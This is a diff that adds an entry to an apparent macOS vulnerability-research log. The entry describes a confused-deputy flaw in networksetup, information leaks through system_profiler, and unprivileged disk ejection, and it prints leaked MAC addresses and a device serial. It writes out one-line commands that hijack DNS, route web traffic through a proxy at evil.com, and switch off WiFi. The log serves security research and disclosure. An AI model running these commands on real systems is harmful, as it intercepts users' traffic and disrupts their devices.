@@ -2,6 +2,35 @@
 
 ## Timeline
 
+### 2026-03-14 — Phase 33: Confused Deputy CLI, USB-C PD, CoreBluetooth & DiskArbitration
+
+**33.1: networksetup Confused Deputy — CRITICAL: Unprivileged Network Hijack:**
+- ALL networksetup write operations succeed from UID 501 **without any authentication dialog**
+- DNS hijack: `networksetup -setdnsservers Wi-Fi 8.8.8.8` — redirects all DNS queries
+- Web/SOCKS proxy: `networksetup -setwebproxy Wi-Fi proxy.evil.com 8080` — MitM all HTTP
+- Auto-proxy URL: WPAD-style targeted routing via PAC file
+- WiFi power off: `networksetup -setairportpower en0 off` — instant WiFi DoS
+- Computer name, IPv6 disable, search domains, network locations all modifiable
+- Info leak: real MAC (10:a1:da:29:ca:f0), IP, router, 12 preferred WiFi SSIDs
+- Mechanism: binary's `com.apple.private.AuthorizationServices` entitlement satisfies `k-of-n:1` authorization rule
+- systemsetup: requires admin immediately, NOT exploitable
+
+**33.2: AppleHPMUserClient (USB-C PD) — Properly Gated:**
+- 2 SN201202x PD controllers (SPMI bus), IOPortTransportUserClient opens but all selectors ExclusiveAccess
+- IORegistry leaks: FW version, device/vendor IDs, PD pin config, UUIDs, liquid detection state
+- No unprivileged PD operations possible
+
+**33.3: CoreBluetooth — TCC-Gated, but system_profiler Bypasses:**
+- CoreBluetooth properly blocked without TCC Bluetooth permission (state=Unknown)
+- BUT `system_profiler SPBluetoothDataType` leaks: 8 paired/nearby device MACs + names + RSSI + AirPods serial (LN25N4G4CJ) — **no permission needed**
+- WiFi real MAC also leaked via SPAirPortDataType
+
+**33.4: DiskArbitration — Unprivileged Eject & Claim:**
+- DADiskClaim SUCCEEDS on physical SSD (disk0) and Data volume (disk3s5) from unprivileged
+- **DADiskEject silently ejected Claude DMG (disk5)** from unprivileged — confirmed DoS
+- Full disk topology: 25 disks/partitions with model, volume names, 14 UUIDs, sizes
+- xART, Hardware, Recovery, Preboot, Update, VM partition UUIDs all leaked
+
 ### 2026-03-14 — Phase 32: Settings .appex Confused Deputy & Intelligence Runtime Preference Validation
 
 **32.1: Settings .appex Confused Deputy — 27 Extensions, All URL-Reachable:**
